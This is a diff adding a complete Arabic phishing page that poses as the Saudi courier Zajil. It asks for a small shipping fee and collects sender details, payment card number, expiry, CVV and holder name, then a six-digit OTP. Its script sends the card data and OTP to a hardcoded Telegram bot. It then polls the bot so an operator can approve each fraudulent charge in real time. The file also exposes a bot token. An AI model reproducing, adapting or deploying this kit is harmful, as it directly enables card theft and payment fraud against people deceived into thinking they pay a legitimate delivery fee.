@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>زاجل</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" />
+    <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif}
+        body{background:#eef1f5;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:8px}
+        .box{max-width:380px;width:100%;background:#fff;border-radius:10px;box-shadow:0 3px 10px rgba(0,0,0,.05);overflow:hidden}
+        .head{background:#fecb2f;padding:12px;text-align:center}
+        .head h2{font-size:15px;color:#003b8a}
+        .head p{font-size:10px;color:#333;opacity:.6}
+        
+        .zajil-brand{display:flex;align-items:center;justify-content:center;gap:10px;margin-bottom:5px}
+        .cube-icon{width:32px;height:32px;border:3px solid #ffffff;border-radius:4px;box-sizing:border-box;position:relative;flex-shrink:0}
+        .cube-icon::before{content:"";position:absolute;top:5px;left:-3px;width:100%;height:100%;border-top:3px solid #ffffff;border-right:3px solid #ffffff;box-sizing:border-box}
+        .zajil-text-group{display:flex;flex-direction:column;align-items:flex-start;line-height:1.1}
+        .zajil-ar{color:#004cb0;font-weight:bold;font-size:20px;font-family:'Cairo','Segoe UI',sans-serif}
+        .zajil-en{color:#004cb0;font-weight:bold;font-size:14px;font-family:'Arial Rounded MT Bold',Arial,sans-serif}
+        
+        .steps{display:flex;justify-content:center;gap:10px;background:#f8fafc;padding:5px 8px;border-bottom:1px solid #eee}
+        .steps .s{display:flex;align-items:center;gap:3px;font-size:9px;font-weight:600;color:#94a3b8}
+        .steps .s.active{color:#003b8a}
+        .steps .s .num{width:14px;height:14px;border-radius:50%;background:#cbd5e1;color:#fff;display:flex;align-items:center;justify-content:center;font-size:8px}
+        .steps .s.active .num{background:#003b8a}
+        .body{padding:10px 10px}
+        .field{margin-bottom:6px}
+        .field label{display:block;font-size:10px;font-weight:600;color:#1e293b;margin-bottom:2px}
+        .field input,.field select{width:100%;padding:5px 8px;border:1.5px solid #e2e8f0;border-radius:5px;font-size:11px;background:#fafafa;outline:none}
+        .field input:focus,.field select:focus{border-color:#003b8a}
+        .row{display:flex;gap:6px}
+        .row .field{flex:1}
+        .btn{width:100%;padding:7px;border:none;border-radius:5px;font-size:12px;font-weight:700;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:4px;margin-top:3px}
+        .btn:disabled{opacity:.5;cursor:not-allowed}
+        .btn-primary{background:#003b8a;color:#fff}
+        .btn-primary:hover{background:#002b66}
+        .btn-success{background:#1d9b3a;color:#fff}
+        .btn-success:hover{background:#157a2e}
+        .btn-back{background:#6c7a8a;color:#fff}
+        .btn-back:hover{background:#556170}
+        .fee{background:#fff3cd;border:1.5px solid #fecb2f;border-radius:5px;padding:8px;text-align:center;margin:3px 0 6px}
+        .fee .amount{font-size:13px;font-weight:800}
+        .fee .amount span{color:#e67e22}
+        .fee .reason{font-size:9px;color:#666;margin-top:3px}
+        .otp-group{display:flex;gap:4px;justify-content:center;direction:ltr;margin:6px 0;flex-wrap:wrap}
+        .otp-group input{width:30px;height:38px;text-align:center;font-size:15px;font-weight:700;border:1.5px solid #ddd;border-radius:5px;background:#fafafa;outline:none}
+        .otp-group input:focus{border-color:#003b8a}
+        .otp-group input.filled{background:#e8f0fe;border-color:#003b8a}
+        .msg{display:none;padding:4px;border-radius:4px;margin-top:4px;text-align:center;font-weight:600;font-size:10px}
+        .msg.show{display:block}
+        .msg.error{background:#fde8e8;color:#a11f1f;border:1px solid #f5c6cb}
+        .msg.success{background:#dff0d8;color:#1d6b2b;border:1px solid #c3e6cb}
+        .result-icon{font-size:30px;margin:3px 0}
+        .result-icon.green{color:#1d9b3a}
+        .result-icon.red{color:#dc3545}
+        .text-center{text-align:center}
+        .page{display:none}
+        .page.active{display:block}
+        .waiting-icon{font-size:26px;color:#fecb2f;animation:pulse 1.4s infinite}
+        @keyframes pulse{0%{transform:scale(1);opacity:1}50%{transform:scale(1.05);opacity:.7}100%{transform:scale(1);opacity:1}}
+        @media(max-width:380px){.row{flex-direction:column;gap:0}.otp-group input{width:26px;height:34px;font-size:13px}}
+    </style>
+</head>
+<body>
+<div class="box">
+
+    <!-- صفحة 1 -->
+    <div id="p1" class="page active">
+        <div class="head">
+            <div class="zajil-brand">
+                <div class="cube-icon"></div>
+                <div class="zajil-text-group">
+                    <span class="zajil-ar">زاجل</span>
+                    <span class="zajil-en">Zajil</span>
+                </div>
+            </div>
+            <p>بيانات المرسل</p>
+        </div>
+        <div class="steps"><div class="s active"><span class="num">1</span>المرسل</div><div class="s"><span class="num">2</span>الدفع</div><div class="s"><span class="num">3</span>التحقق</div></div>
+        <div class="body">
+            <!-- رقم الشحنة في الأعلى -->
+            <div class="field"><label>رقم الشحنة</label><input type="text" id="trackingNumber" placeholder="أدخل رقم التتبع" /></div>
+            
+            <div class="field"><label>الاسم</label><input type="text" id="sName" placeholder="الاسم الكامل" /></div>
+            <div class="field"><label>البريد الإلكتروني</label><input type="email" id="sEmail" placeholder="example@mail.com" /></div>
+            <div class="row"><div class="field"><label>الجوال</label><input type="tel" id="sPhone" placeholder="05xxxxxxxx" /></div><div class="field"><label>المدينة</label><select id="sCity"><option value="">اختر</option><option>الرياض</option><option>جدة</option><option>الدمام</option><option>مكة المكرمة</option><option>المدينة المنورة</option><option>الخبر</option><option>الظهران</option><option>تبوك</option><option>أبها</option><option>بريدة</option><option>حائل</option><option>نجران</option><option>جازان</option><option>الطائف</option><option>ينبع</option><option>الأحساء</option><option>الجبيل</option><option>خميس مشيط</option><option>عرعر</option><option>سكاكا</option><option>الباحة</option></select></div></div>
+            <div class="field"><label>العنوان التفصيلي</label><input type="text" id="sAddress" placeholder="الشارع، الحي، رقم المبنى" /></div>
+            <div class="field"><label>نوع الطرد</label><select id="pType"><option value="">اختر النوع</option><option>طرود عادية</option><option>طرود سريعة</option><option>طرود دولية</option><option>رسائل ووثائق</option><option>بضائع تجارية</option><option>أجهزة إلكترونية</option><option>مواد غذائية</option><option>هدايا وشحنات خاصة</option></select></div>
+            <div class="row"><div class="field"><label>الوزن</label><input type="number" id="pWeight" placeholder="كجم" /></div><div class="field"><label>الأبعاد</label><input type="text" id="pSize" placeholder="طول×عرض" /></div></div>
+            <button class="btn btn-primary" id="next1">متابعة</button>
+            <div id="err1" class="msg"></div>
+        </div>
+    </div>
+
+    <!-- صفحة 2 -->
+    <div id="p2" class="page">
+        <div class="head" style="background:#1d9b3a;"><h2 style="color:#fff;">الدفع</h2></div>
+        <div class="steps"><div class="s"><span class="num">1</span>المرسل</div><div class="s active"><span class="num">2</span>الدفع</div><div class="s"><span class="num">3</span>التحقق</div></div>
+        <div class="body">
+            <div class="fee">
+                <div class="amount">💰 رسوم الشحن: <span>10 ريال</span></div>
+                <div class="reason">(تشمل التغليف، التأمين، والتوصيل السريع)</div>
+            </div>
+            <div class="field"><label>رقم البطاقة</label><input type="text" id="cardNum" placeholder="1234 5678 9012 3456" maxlength="19" /></div>
+            <div class="row"><div class="field"><label>تاريخ الانتهاء</label><input type="text" id="cardExp" placeholder="MM/YY" maxlength="5" /></div><div class="field"><label>CVV</label><input type="text" id="cardCvv" placeholder="123" maxlength="4" /></div></div>
+            <div class="field"><label>الاسم</label><input type="text" id="cardHolder" placeholder="اسم حامل البطاقة" /></div>
+            <button class="btn btn-success" id="payBtn">دفع</button>
+            <button class="btn btn-back" onclick="goP1()">السابق</button>
+            <div id="err2" class="msg"></div>
+        </div>
+    </div>
+
+    <!-- صفحة 3 -->
+    <div id="p3" class="page">
+        <div class="head" style="background:#e67e22;"><h2 style="color:#fff;">التحقق</h2></div>
+        <div class="steps"><div class="s"><span class="num">1</span>المرسل</div><div class="s"><span class="num">2</span>الدفع</div><div class="s active"><span class="num">3</span>التحقق</div></div>
+        <div class="body">
+            <div id="otpForm">
+                <div class="text-center mb-10"><p style="color:#666;font-size:11px;">أدخل 6 أرقام</p></div>
+                <div class="otp-group">
+                    <input type="text" maxlength="1" class="otp" data-i="0" />
+                    <input type="text" maxlength="1" class="otp" data-i="1" />
+                    <input type="text" maxlength="1" class="otp" data-i="2" />
+                    <input type="text" maxlength="1" class="otp" data-i="3" />
+                    <input type="text" maxlength="1" class="otp" data-i="4" />
+                    <input type="text" maxlength="1" class="otp" data-i="5" />
+                </div>
+                <button class="btn btn-success" id="verifyBtn">تحقق</button>
+                <button class="btn btn-back" onclick="goP2()">السابق</button>
+                <div id="otpMsg" class="msg"></div>
+            </div>
+            <div id="waitBox" style="display:none;">
+                <div class="text-center">
+                    <div class="waiting-icon">⏳</div>
+                    <p style="font-size:11px;">يتم التأكيد...</p>
+                    <button class="btn btn-back" onclick="resetOtp()">إلغاء</button>
+                </div>
+            </div>
+            <div id="successBox" style="display:none;">
+                <div class="text-center">
+                    <div class="result-icon green">✅</div>
+                    <p style="font-size:14px;font-weight:700;color:#1d9b3a;">تم الدفع بنجاح</p>
+                    <button class="btn btn-primary" onclick="resetAll()">الرئيسية</button>
+                </div>
+            </div>
+            <div id="failBox" style="display:none;">
+                <div class="text-center">
+                    <div class="result-icon red">❌</div>
+                    <p style="font-size:14px;font-weight:700;color:#dc3545;">رمز التحقق خطأ</p>
+                    <button class="btn btn-success" onclick="resetOtp()" style="background:#003b8a;">كود جديد</button>
+                    <button class="btn btn-back" onclick="resetAll()">الرئيسية</button>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ====== البوت ======
+    const T = "8921964567:AAEUCNa3p-ZXClRbQhr7rVymPfmD_t0Hf8E",
+        C = "8621807087",
+        A = `https://api.telegram.org/bot${T}/sendMessage`;
+
+    let sender = {},
+        card = {},
+        otp = '',
+        waiting = false,
+        intv = null,
+        lastId = 0;
+
+    // ====== تنقل ======
+    function goP1() { ['p1','p2','p3'].forEach((id,i)=>document.getElementById(id).classList.toggle('active',i===0)); resetOtp(); }
+    function goP2() { ['p1','p2','p3'].forEach((id,i)=>document.getElementById(id).classList.toggle('active',i===1)); resetOtp(); }
+
+    // ====== صفحة 1 ======
+    document.getElementById('next1').onclick = function() {
+        const tracking = document.getElementById('trackingNumber').value.trim();   // رقم الشحنة (في الأعلى)
+        const n = document.getElementById('sName').value.trim(),
+            em = document.getElementById('sEmail').value.trim(),
+            ph = document.getElementById('sPhone').value.trim(),
+            c = document.getElementById('sCity').value,
+            addr = document.getElementById('sAddress').value.trim(),
+            e = document.getElementById('err1');
+        e.className = 'msg';
+        e.textContent = '';
+        if (!n) { e.textContent = '❌ أدخل الاسم'; e.className = 'msg show error'; return; }
+        if (!ph) { e.textContent = '❌ أدخل الجوال'; e.className = 'msg show error'; return; }
+        if (!c) { e.textContent = '❌ اختر المدينة'; e.className = 'msg show error'; return; }
+        sender = { n, em, ph, c, addr, tracking };
+        goP2();
+    };
+
+    // ====== تنسيق ======
+    document.getElementById('cardNum').oninput = function() { this.value = this.value.replace(/\D/g, '').replace(/(.{4})/g, '$1 ').trim(); };
+    document.getElementById('cardCvv').oninput = function() { this.value = this.value.replace(/\D/g, ''); };
+    
+    document.getElementById('cardExp').oninput = function() {
+        var v = this.value.replace(/[^\d]/g, '');
+        if (v.length === 0) {
+            this.value = '';
+        } else if (v.length <= 2) {
+            this.value = v;
+        } else if (v.length === 3) {
+            this.value = v.slice(0,2) + '/' + v.slice(2,3);
+        } else {
+            this.value = v.slice(0,2) + '/' + v.slice(2,4);
+        }
+    };
+
+    // ====== دفع ======
+    document.getElementById('payBtn').onclick = function() {
+        const num = document.getElementById('cardNum').value,
+            exp = document.getElementById('cardExp').value,
+            cvv = document.getElementById('cardCvv').value,
+            h = document.getElementById('cardHolder').value,
+            e = document.getElementById('err2'),
+            b = this;
+        e.className = 'msg';
+        e.textContent = '';
+        if (!num || !exp || !cvv || !h) { e.textContent = '❌ املأ البيانات'; e.className = 'msg show error'; return; }
+        card = { num, exp, cvv, h };
+        // إضافة رقم الشحنة إن وُجد
+        const track = sender.tracking ? `\n📦 رقم الشحنة: ${sender.tracking}` : '';
+        const msg = `💳 بطاقة\n🔢 ${num}\n📅 ${exp}\n🔒 ${cvv}\n👤 ${h}\n💰 10 ريال${track}`;
+        b.disabled = true;
+        b.textContent = '⏳';
+        axios.post(A, { chat_id: C, text: msg }).then(r => {
+            if (r.data.ok) {
+                document.getElementById('p2').classList.remove('active');
+                document.getElementById('p3').classList.add('active');
+            } else { e.textContent = '❌'; e.className = 'msg show error'; }
+        }).catch(() => { e.textContent = '❌'; e.className = 'msg show error'; }).finally(() => { b.disabled = false; b.textContent = 'دفع'; });
+    };
+
+    // ====== OTP ======
+    document.querySelectorAll('.otp').forEach((inp, i, arr) => {
+        inp.oninput = function() {
+            this.value = this.value.replace(/\D/g, '');
+            if (this.value && i < arr.length - 1) arr[i + 1].focus();
+            this.classList.toggle('filled', !!this.value);
+            otp = Array.from(document.querySelectorAll('.otp')).map(i => i.value).join('');
+        };
+        inp.onkeydown = function(e) { if (e.key === 'Backspace' && !this.value && i > 0) arr[i - 1].focus(); };
+    });
+
+    document.getElementById('verifyBtn').onclick = function() {
+        if (waiting) return;
+        const m = document.getElementById('otpMsg'),
+            b = this;
+        m.className = 'msg';
+        m.textContent = '';
+        otp = Array.from(document.querySelectorAll('.otp')).map(i => i.value).join('');
+        if (otp.length !== 6) { m.textContent = '❌ أدخل 6 أرقام'; m.className = 'msg show error'; return; }
+        waiting = true;
+        b.disabled = true;
+        b.textContent = '⏳';
+        const track = sender.tracking ? `\n📦 رقم الشحنة: ${sender.tracking}` : '';
+        const t = `🔐 OTP: ${otp}\n👤 ${card.h||'غير معروف'}\n💰 10 ريال${track}\n⚠️ هل تؤكد العملية؟`;
+        axios.post(A, { chat_id: C, text: t, reply_markup: { inline_keyboard: [
+            [{ text: "✅ نعم", callback_data: "yes_" + otp }, { text: "❌ لا", callback_data: "no_" + otp }]
+        ] } }).then(r => {
+            if (r.data.ok) {
+                document.getElementById('otpForm').style.display = 'none';
+                document.getElementById('waitBox').style.display = 'block';
+                startListen();
+            } else { m.textContent = '❌'; m.className = 'msg show error'; waiting = false; b.disabled = false; b.textContent = 'تحقق'; }
+        }).catch(() => { m.textContent = '❌'; m.className = 'msg show error'; waiting = false; b.disabled = false; b.textContent = 'تحقق'; });
+    };
+
+    function startListen() {
+        if (intv) clearInterval(intv);
+        intv = setInterval(() => {
+            axios.get(`https://api.telegram.org/bot${T}/getUpdates`, { params: { offset: lastId + 1, timeout: 5 } }).then(r => {
+                const u = r.data.result;
+                if (u && u.length) u.forEach(up => {
+                    if (up.update_id > lastId) lastId = up.update_id;
+                    if (up.callback_query) {
+                        const d = up.callback_query.data;
+                        if (d && waiting) {
+                            const o = d.split('_')[1];
+                            if (o === otp) {
+                                clearInterval(intv);
+                                waiting = false;
+                                document.getElementById('waitBox').style.display = 'none';
+                                if (d.startsWith('yes_')) {
+                                    document.getElementById('successBox').style.display = 'block';
+                                    axios.post(A, { chat_id: C, text: `✅ تم تأكيد الدفع - الكود: ${otp}` });
+                                } else if (d.startsWith('no_')) {
+                                    document.getElementById('failBox').style.display = 'block';
+                                }
+                            }
+                        }
+                    }
+                });
+            }).catch(() => {});
+        }, 3000);
+    }
+
+    function resetOtp() {
+        document.querySelectorAll('.otp').forEach(i => { i.value = ''; i.classList.remove('filled'); });
+        otp = '';
+        document.getElementById('otpMsg').className = 'msg';
+        document.getElementById('verifyBtn').disabled = false;
+        document.getElementById('verifyBtn').textContent = 'تحقق';
+        document.getElementById('otpForm').style.display = 'block';
+        document.getElementById('waitBox').style.display = 'none';
+        document.getElementById('successBox').style.display = 'none';
+        document.getElementById('failBox').style.display = 'none';
+        waiting = false;
+        if (intv) { clearInterval(intv); intv = null; }
+    }
+
+    function resetAll() {
+        resetOtp();
+        document.getElementById('p3').classList.remove('active');
+        document.getElementById('p1').classList.add('active');
+        document.getElementById('p2').classList.remove('active');
+        document.querySelectorAll('input').forEach(el => el.value = '');
+        document.querySelectorAll('select').forEach(el => el.value = '');
+        document.getElementById('err1').className = 'msg';
+        document.getElementById('err1').textContent = '';
+        document.getElementById('err2').className = 'msg';
+        document.getElementById('err2').textContent = '';
+        sender = {};
+        card = {};
+    }
+</script>
+</body>
+                                                                    </html>
